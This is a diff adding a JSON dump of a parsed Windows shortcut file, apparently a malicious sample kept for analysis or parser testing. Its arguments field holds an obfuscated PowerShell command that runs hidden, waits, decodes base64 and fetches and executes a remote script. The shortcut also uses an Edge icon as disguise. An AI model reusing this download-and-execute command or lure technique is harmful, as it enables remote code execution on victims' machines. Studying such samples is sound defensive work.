@@ -1,0 +1,110 @@
+{
+    "data": {
+        "command_line_arguments": "-Sta -w h -Command Start-Sleep -S 30; $fwY = 'aQBlAHgAIAAoAGkAcgBtACAAJwBoAHQAdABwAHMAOgAvAC8AcgBhAHcALgBnAGkAdABoAHUAYgB1AHMAZQByAGMAbwBuAHQAZQBuAHQALgBjAG8AbQAvAFAAbwBlAGwAaQB0AHIAZQAyADIALwBwAHMALwByAGUAZgBzAC8AaABlAGEAZABzAC8AbQBhAGkAbgAvAGcAYQB0AGUALgBwAHMAMQAnACkA'; iex ([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String($fwY)))",
+        "icon_location": "%ProgramFiles(x86)%\\\\Microsoft\\\\Edge\\\\Application\\\\msedge.exe",
+        "relative_path": "..\\..\\..\\..\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "working_directory": "C:\\Users\\Administrator\\\\Music"
+    },
+    "extra": {
+        "KNOWN_FOLDER_LOCATION_BLOCK": {
+            "known_folder_id": "1AC14E77-02E7-4E5D-B744-2EB1AE5198B7",
+            "offset": 221,
+            "size": 28
+        },
+        "METADATA_PROPERTIES_BLOCK": {
+            "property_store": [
+                {
+                    "format_id": "46588AE2-4CBC-4338-BBFC-139326986DCE",
+                    "serialized_property_values": [
+                        {
+                            "id": 4,
+                            "value": "S-1-5-21-3333583805-2625453883-2232683901-500",
+                            "value_size": 109,
+                            "value_type": "VT_LPWSTR"
+                        }
+                    ],
+                    "storage_size": 137,
+                    "version": "0x53505331"
+                }
+            ],
+            "size": 149
+        },
+        "SPECIAL_FOLDER_LOCATION_BLOCK": {
+            "offset": 221,
+            "size": 16,
+            "special_folder_id": 37
+        }
+    },
+    "header": {
+        "accessed_time": null,
+        "creation_time": null,
+        "file_flags": [],
+        "file_size": 0,
+        "guid": "00021401-0000-0000-C000-000000000046",
+        "hotkey": "UNSET - UNSET {0x0000}",
+        "icon_index": 0,
+        "link_flags": [
+            "HasTargetIDList",
+            "HasRelativePath",
+            "HasWorkingDir",
+            "HasArguments",
+            "HasIconLocation",
+            "IsUnicode"
+        ],
+        "modified_time": null,
+        "r_file_flags": 0,
+        "r_hotkey": 0,
+        "r_link_flags": 249,
+        "windowstyle": "SW_SHOWMINNOACTIVE"
+    },
+    "link_info": {},
+    "target": {
+        "items": [
+            {
+                "class": "Root Folder",
+                "guid": "20D04FE0-3AEA-1069-A2D8-08002B30309D",
+                "sort_index": "My Computer"
+            },
+            {
+                "class": "Volume Item",
+                "data": null,
+                "flags": "0xf"
+            },
+            {
+                "class": "File entry",
+                "file_attribute_flags": 16,
+                "file_size": 0,
+                "flags": "Is directory",
+                "primary_name": "Windows"
+            },
+            {
+                "class": "File entry",
+                "file_attribute_flags": 16,
+                "file_size": 0,
+                "flags": "Is directory",
+                "primary_name": "System32"
+            },
+            {
+                "class": "File entry",
+                "file_attribute_flags": 16,
+                "file_size": 0,
+                "flags": "Is directory",
+                "primary_name": "WindowsPowerShell"
+            },
+            {
+                "class": "File entry",
+                "file_attribute_flags": 16,
+                "file_size": 0,
+                "flags": "Is directory",
+                "primary_name": "v1.0"
+            },
+            {
+                "class": "File entry",
+                "file_attribute_flags": 0,
+                "file_size": 0,
+                "flags": "Is file",
+                "primary_name": "powershell.exe"
+            }
+        ]
+    }
+}
